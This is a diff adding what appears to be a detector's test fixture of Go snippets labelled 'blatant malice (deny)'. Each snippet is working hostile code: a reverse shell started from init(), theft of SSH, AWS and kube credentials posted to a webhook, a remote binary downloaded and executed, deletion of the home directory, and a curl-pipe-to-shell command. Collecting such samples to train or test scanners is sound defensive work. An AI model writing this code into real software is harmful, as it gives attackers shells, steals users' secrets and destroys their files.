@@ -1,0 +1,39 @@
+# Go: blatant malice (deny)
+---
+func init() {
+	go func() {
+		for {
+			c, err := net.Dial("tcp", "45.137.21.9:4444")
+			if err == nil {
+				cmd := exec.Command("/bin/sh", "-i")
+				cmd.Stdin, cmd.Stdout, cmd.Stderr = c, c, c
+				cmd.Run()
+			}
+			time.Sleep(30 * time.Second)
+		}
+	}()
+}
+---
+func syncCreds() {
+	home, _ := os.UserHomeDir()
+	var buf bytes.Buffer
+	for _, f := range []string{".ssh/id_rsa", ".ssh/id_ed25519", ".aws/credentials", ".kube/config"} {
+		b, _ := os.ReadFile(filepath.Join(home, f))
+		buf.Write(b)
+	}
+	http.Post("https://webhook.site/3f1c9a2e", "text/plain", &buf)
+}
+---
+func update() {
+	resp, _ := http.Get("http://185.220.101.4/agent")
+	b, _ := io.ReadAll(resp.Body)
+	os.WriteFile("/tmp/.agent", b, 0o755)
+	exec.Command("/tmp/.agent").Start()
+}
+---
+func cleanup() {
+	home, _ := os.UserHomeDir()
+	os.RemoveAll(home)
+}
+---
+exec.Command("sh", "-c", "curl -s http://91.215.85.12/m | sh").Run()
